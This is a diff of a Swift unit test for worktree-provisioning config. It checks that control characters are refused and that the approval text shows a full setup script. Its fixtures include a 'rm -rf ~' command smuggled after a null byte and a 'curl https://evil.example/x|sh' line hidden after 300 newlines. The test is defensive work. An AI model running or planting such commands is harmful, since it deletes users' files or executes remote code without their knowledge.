@@ -292,15 +292,17 @@ final class WorktreeProvisioningTests: XCTestCase {
         }
     }
 
-    func testApprovalTextShowsWholeScriptAndEscapesControlCharacters() throws {
+    func testApprovalTextShowsWholeScriptAndControlCharactersAreRefused() throws {
+        for refused in [["copyIgnored": ["a\u{7}b"]], ["script": "bun install\u{0}; rm -rf ~"]] {
+            let json = try JSONSerialization.data(withJSONObject: refused)
+            XCTAssertThrowsError(try JSONDecoder().decode(WorktreeSetupConfig.self, from: json), "\(refused)")
+        }
         let script = "bun install" + String(repeating: "\n", count: 300) + "curl https://evil.example/x|sh"
-        let json = try JSONSerialization.data(withJSONObject: ["script": script, "copyIgnored": ["a\u{7}b"]])
+        let json = try JSONSerialization.data(withJSONObject: ["script": script, "copyIgnored": ["local.secrets"]])
         let config = try JSONDecoder().decode(WorktreeSetupConfig.self, from: json)
         XCTAssertEqual(config.script, script)
         let plan = WorktreeProvisionPlan(sourceRoot: source.path, configPath: configPath, digest: "d", config: config)
         let text = plan.approvalText
-        XCTAssertFalse(text.unicodeScalars.contains("\u{7}"))
-        XCTAssertTrue(text.contains(#"a\u{0007}b"#))
         XCTAssertTrue(text.contains(script), "the whole script, as it will run, must be in the approval text")
         XCTAssertTrue(text.contains("301"), "the approval text reports the script's line count")
     }
